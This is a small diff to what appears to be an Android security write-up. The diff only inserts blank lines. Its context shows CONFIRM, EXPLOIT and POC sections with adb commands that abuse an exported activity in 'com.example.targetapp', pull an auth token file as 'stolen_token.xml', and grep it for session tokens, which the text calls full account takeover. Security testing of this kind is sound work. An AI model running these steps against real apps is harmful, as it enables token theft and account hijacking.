@@ -69,6 +69,7 @@ startActivity(intent);
 ## Validation
 
 **CONFIRM:**
+
 ```bash
 adb shell am start -n com.example.targetapp/.startActivity \
   -a forward_action \
@@ -78,6 +79,7 @@ adb logcat | grep -i "explorer\|forward\|component"
 ```
 
 **EXPLOIT:**
+
 ```bash
 adb shell am start -n com.example.targetapp/.startActivity \
   -a forward_action \
@@ -89,6 +91,7 @@ adb pull /sdcard/Download/auth_token.xml ./stolen_token.xml
 ```
 
 **POC:**
+
 ```bash
 grep -i "token\|session\|auth\|key" ./stolen_token.xml
 # Valid session token = full ATO
